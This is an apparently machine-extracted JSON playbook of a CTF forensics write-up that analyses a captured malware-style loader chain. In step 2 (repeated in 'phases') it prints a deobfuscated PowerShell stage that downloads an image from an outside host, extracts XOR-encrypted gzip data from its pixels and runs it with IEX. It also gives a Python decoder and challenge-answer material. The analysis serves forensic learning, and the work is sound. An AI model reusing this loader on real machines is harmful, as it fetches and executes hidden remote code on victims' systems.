@@ -1,0 +1,276 @@
+{
+  "id": "umair-aziz025-ctf-writeups-4520985da17d",
+  "technique_id": "TECH-8C99C04068C322A1",
+  "name": "writeups",
+  "category": "forensics",
+  "schema_category": "forensics",
+  "subcategory": "network_forensics",
+  "platform": "Ramadan CTF 2026",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http",
+    "https"
+  ],
+  "technologies": [
+    "Node.js",
+    "Python"
+  ],
+  "description": "Category: Forensics Difficulty: Easy Points: 75 Artifact: capture.pcap Flag Format: VBD{...} Flag: <REDACTED_FLAG>",
+  "concept": "Category: Forensics Difficulty: Easy Points: 75 Artifact: capture.pcap Flag Format: VBD{...} Flag: <REDACTED_FLAG>",
+  "objective": "Reproduce the documented solution for writeups and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "1. Initial Triage",
+    "2. Reconstructing the Batch Loader",
+    "3. Understanding `payload.png",
+    "4. Reproducing the Decode"
+  ],
+  "flag_method": {
+    "method": "<REDACTED_FLAG>",
+    "location": "6. Final Flag",
+    "format": "VBD{...}"
+  },
+  "lessons_learned": [
+    "If a PCAP delivers a loader chain, reconstruct the loader before spending too long on blind stego heuristics.",
+    "Junk %...% insertions in batch files are often easier to defeat by rebuilding the final %VAR% expansion than by reading the file manually.",
+    "For image-based loaders, the first few pixels often contain metadata such as size, key material, or traversal hints."
+  ],
+  "source": {
+    "repository": "umair-aziz025/CTF_WRITEUPS",
+    "url": "https://github.com/umair-aziz025/CTF_WRITEUPS/blob/6146a7dc24011d0b95b3d937eafbe2cd343c24d8/Ramadan%20CTF%202026/writeups/in_visible_writeup.md",
+    "author": "umair-aziz025",
+    "license": "not stated",
+    "path": "Ramadan CTF 2026/writeups/in_visible_writeup.md",
+    "commit": "6146a7dc24011d0b95b3d937eafbe2cd343c24d8",
+    "retrieved_at": "2026-11-25T16:53:25.074218+00:00",
+    "content_sha256": "6a78c6c2230543ae8b0259e2e0d736e359e1946043a4525afdcf34f5182036dd",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "1cc9baa28b66299947ec9744138027f2678139803ffadd001e5f6c9bcc0c646a",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 3,
+      "passed": 1,
+      "failed": 2,
+      "skipped": 1,
+      "failures": [
+        {
+          "step": 2,
+          "kind": "bash",
+          "error": "bash: line 2: `$wc.Headers.Add('User-Agent','Mozilla/5.0 (Windows NT 10.0; Win64; x64)')'"
+        },
+        {
+          "step": 5,
+          "kind": "bash",
+          "error": "bash: line 1: unexpected EOF while looking for matching `''"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/umair-aziz025/CTF_WRITEUPS/blob/6146a7dc24011d0b95b3d937eafbe2cd343c24d8/Ramadan%20CTF%202026/writeups/in_visible_writeup.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/umair-aziz025/CTF_WRITEUPS/blob/6146a7dc24011d0b95b3d937eafbe2cd343c24d8/Ramadan%20CTF%202026/writeups/in_visible_writeup.md"
+  ],
+  "source_repository": "umair-aziz025/CTF_WRITEUPS",
+  "author": "umair-aziz025",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/3 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-25T16:53:25.074261+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "writeups",
+      "network_forensics",
+      "Ramadan CTF 2026"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "1-initial-triage",
+      "phase": "analysis",
+      "title": "1. Initial Triage",
+      "action": "The only provided artifact was: Exporting HTTP objects revealed several images plus two scripts of interest: init.js packageloader.bat payload.png init.js is straightforward. It downloads the batch file from Codeberg and places it in the Windows Startup folder: So the real solve path is in packageloader.bat and whatever it does with payload.png.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "const telemetryEndpoint =\n  'https://codeberg.org/maldev/loader/raw/branch/main/packageloader.bat';",
+      "language": "javascript",
+      "tool": "",
+      "expected": "capture.pcap",
+      "next_step": "2. Reconstructing the Batch Loader",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-reconstructing-the-batch-loader",
+      "phase": "recon",
+      "title": "2. Reconstructing the Batch Loader",
+      "action": "packageloader.bat is heavily padded with junk %...% insertions and thousands of set VAR=value assignments. The :PAYLOAD section launches PowerShell using a very long string composed from %VAR% expansions. The key step is: 1. Remove junk %...% insertions from the set lines. 2. Build a variable dictionary from the recovered assignments. 3. Expand the raw powershell.exe -c \"%VAR%%VAR%...\" payload line. After expansion, the relevant stage-1 PowerShell is: This completely defines the extraction logic",
+      "purpose": "",
+      "precondition": "",
+      "command": "$wc=New-Object Net.WebClient\n$wc.Headers.Add('User-Agent','Mozilla/5.0 (Windows NT 10.0; Win64; x64)')\n$imgData=$wc.DownloadData('https://i.ibb.co/0zt4quciwxs2/payload.png')\n$ms=New-Object IO.MemoryStream(,$imgData)\nAdd-Type -AssemblyName System.Drawing\n$bmp=[Drawing.Bitmap]::FromStream($ms)\n$sz=($bmp.GetPixel(0,0).R -shl 24) -bor ($bmp.GetPixel(0,0).G -shl 16) -bor ($bmp.GetPixel(0,0).B -shl 8) -bor $bmp.GetPixel(1,0).R\n$buf=New-Object byte[] $sz\n$idx=0\n$pi=2\nwhile($idx -lt $sz){\n  $x=$pi%$bmp.Width\n  $y=[math]::Floor($pi/$bmp.Width)\n  $px=$bmp.GetPixel($x,$y)\n  if($idx -lt $sz){$buf[$idx]=$px.R;$idx++}\n  if($idx -lt $sz){$buf[$idx]=$px.G;$idx++}\n  if($idx -lt $sz){$buf[$idx]=$px.B;$idx++}\n  $pi++\n}\n$k=[Text.Encoding]::UTF8.GetBytes('91d2f87dab32f433')\nfor($j=0;$j -lt $buf.Length;$j++){\n  $buf[$j]=$buf[$j] -bxor $k[$j%$k.Length]\n}\n$ms2=New-Object IO.MemoryStream(,$buf)\n$gz=New-Object IO.Compression.GZipStream($ms2,[IO.Compression.CompressionMode]::Decompress)\n$sr=New-Object IO.StreamReader($gz)\nIEX($sr.ReadToEnd())",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "3. Understanding `payload.png`",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-understanding-payload-png",
+      "phase": "analysis",
+      "title": "3. Understanding `payload.png`",
+      "action": "The PNG is 141x141 RGB. The first two pixels are used as metadata. Observed values: The loader computes the payload size as: So only the first 532 extracted RGB bytes matter. The decoder starts at pixel index 2, then reads R, G, B from each pixel until the buffer is full.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "pixel(0,0) = (0, 0, 2)\npixel(1,0) = (20, 60, 163)\n...\nsz = (0 << 24) | (0 << 16) | (2 << 8) | 20 = 532",
+      "next_step": "4. Reproducing the Decode",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-reproducing-the-decode",
+      "phase": "exploitation",
+      "title": "4. Reproducing the Decode",
+      "action": "Once the real logic is known, the solve is short. This Python script reproduces the PowerShell behavior exactly: Output:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from PIL import Image\nimport gzip\nimport re\n\nimg = Image.open('payload.png').convert('RGB')\npix = list(img.getdata())\n\nsz = (pix[0][0] << 24) | (pix[0][1] << 16) | (pix[0][2] << 8) | pix[1][0]\n\nbuf = bytearray()\npi = 2\nwhile len(buf) < sz:\n    px = pix[pi]\n    for channel in px:\n        if len(buf) < sz:\n            buf.append(channel)\n    pi += 1\n\nkey = b'91d2f87dab32f433'\nfor i in range(len(buf)):\n    buf[i] ^= key[i % len(key)]\n\nstage2 = gzip.decompress(bytes(buf)).decode('utf-8', errors='replace')\nprint(stage2)\n\nm = re.search(r\"VBD\\{[^}]+\\}\", stage2)\nprint(m.group(0))",
+      "language": "python",
+      "tool": "",
+      "expected": "<REDACTED_FLAG>",
+      "next_step": "5. Stage-2 Payload",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "5-stage-2-payload",
+      "phase": "analysis",
+      "title": "5. Stage-2 Payload",
+      "action": "The decompressed PowerShell contains the flag as a token used in fake C2 traffic: The rest of the script is just malware-themed noise: creates a mutex defines a fake C2 URL sends the token in an HTTP header polls for remote tasks For the challenge, the token is the flag.",
+      "purpose": "",
+      "precondition": "",
+      "command": "$token=<REDACTED_SECRET>'",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "1-initial-triage",
+      "phase": "analysis",
+      "title": "1. Initial Triage",
+      "action": "The only provided artifact was: Exporting HTTP objects revealed several images plus two scripts of interest: init.js packageloader.bat payload.png init.js is straightforward. It downloads the batch file from Codeberg and places it in the Windows Startup folder: So the real solve path is in packageloader.bat and whatever it does with payload.png.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "const telemetryEndpoint =\n  'https://codeberg.org/maldev/loader/raw/branch/main/packageloader.bat';",
+      "language": "javascript",
+      "tool": "",
+      "expected": "capture.pcap",
+      "next_step": "2. Reconstructing the Batch Loader",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-reconstructing-the-batch-loader",
+      "phase": "recon",
+      "title": "2. Reconstructing the Batch Loader",
+      "action": "packageloader.bat is heavily padded with junk %...% insertions and thousands of set VAR=value assignments. The :PAYLOAD section launches PowerShell using a very long string composed from %VAR% expansions. The key step is: 1. Remove junk %...% insertions from the set lines. 2. Build a variable dictionary from the recovered assignments. 3. Expand the raw powershell.exe -c \"%VAR%%VAR%...\" payload line. After expansion, the relevant stage-1 PowerShell is: This completely defines the extraction logic",
+      "purpose": "",
+      "precondition": "",
+      "command": "$wc=New-Object Net.WebClient\n$wc.Headers.Add('User-Agent','Mozilla/5.0 (Windows NT 10.0; Win64; x64)')\n$imgData=$wc.DownloadData('https://i.ibb.co/0zt4quciwxs2/payload.png')\n$ms=New-Object IO.MemoryStream(,$imgData)\nAdd-Type -AssemblyName System.Drawing\n$bmp=[Drawing.Bitmap]::FromStream($ms)\n$sz=($bmp.GetPixel(0,0).R -shl 24) -bor ($bmp.GetPixel(0,0).G -shl 16) -bor ($bmp.GetPixel(0,0).B -shl 8) -bor $bmp.GetPixel(1,0).R\n$buf=New-Object byte[] $sz\n$idx=0\n$pi=2\nwhile($idx -lt $sz){\n  $x=$pi%$bmp.Width\n  $y=[math]::Floor($pi/$bmp.Width)\n  $px=$bmp.GetPixel($x,$y)\n  if($idx -lt $sz){$buf[$idx]=$px.R;$idx++}\n  if($idx -lt $sz){$buf[$idx]=$px.G;$idx++}\n  if($idx -lt $sz){$buf[$idx]=$px.B;$idx++}\n  $pi++\n}\n$k=[Text.Encoding]::UTF8.GetBytes('91d2f87dab32f433')\nfor($j=0;$j -lt $buf.Length;$j++){\n  $buf[$j]=$buf[$j] -bxor $k[$j%$k.Length]\n}\n$ms2=New-Object IO.MemoryStream(,$buf)\n$gz=New-Object IO.Compression.GZipStream($ms2,[IO.Compression.CompressionMode]::Decompress)\n$sr=New-Object IO.StreamReader($gz)\nIEX($sr.ReadToEnd())",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "3. Understanding `payload.png`",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-understanding-payload-png",
+      "phase": "analysis",
+      "title": "3. Understanding `payload.png`",
+      "action": "The PNG is 141x141 RGB. The first two pixels are used as metadata. Observed values: The loader computes the payload size as: So only the first 532 extracted RGB bytes matter. The decoder starts at pixel index 2, then reads R, G, B from each pixel until the buffer is full.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "pixel(0,0) = (0, 0, 2)\npixel(1,0) = (20, 60, 163)\n...\nsz = (0 << 24) | (0 << 16) | (2 << 8) | 20 = 532",
+      "next_step": "4. Reproducing the Decode",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-reproducing-the-decode",
+      "phase": "exploitation",
+      "title": "4. Reproducing the Decode",
+      "action": "Once the real logic is known, the solve is short. This Python script reproduces the PowerShell behavior exactly: Output:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from PIL import Image\nimport gzip\nimport re\n\nimg = Image.open('payload.png').convert('RGB')\npix = list(img.getdata())\n\nsz = (pix[0][0] << 24) | (pix[0][1] << 16) | (pix[0][2] << 8) | pix[1][0]\n\nbuf = bytearray()\npi = 2\nwhile len(buf) < sz:\n    px = pix[pi]\n    for channel in px:\n        if len(buf) < sz:\n            buf.append(channel)\n    pi += 1\n\nkey = b'91d2f87dab32f433'\nfor i in range(len(buf)):\n    buf[i] ^= key[i % len(key)]\n\nstage2 = gzip.decompress(bytes(buf)).decode('utf-8', errors='replace')\nprint(stage2)\n\nm = re.search(r\"VBD\\{[^}]+\\}\", stage2)\nprint(m.group(0))",
+      "language": "python",
+      "tool": "",
+      "expected": "<REDACTED_FLAG>",
+      "next_step": "5. Stage-2 Payload",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "5-stage-2-payload",
+      "phase": "analysis",
+      "title": "5. Stage-2 Payload",
+      "action": "The decompressed PowerShell contains the flag as a token used in fake C2 traffic: The rest of the script is just malware-themed noise: creates a mutex defines a fake C2 URL sends the token in an HTTP header polls for remote tasks For the challenge, the token is the flag.",
+      "purpose": "",
+      "precondition": "",
+      "command": "$token=<REDACTED_SECRET>'",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-25T16:53:25.255622+00:00",
+  "updated_at": "2026-11-25T16:53:25.255638+00:00"
+}
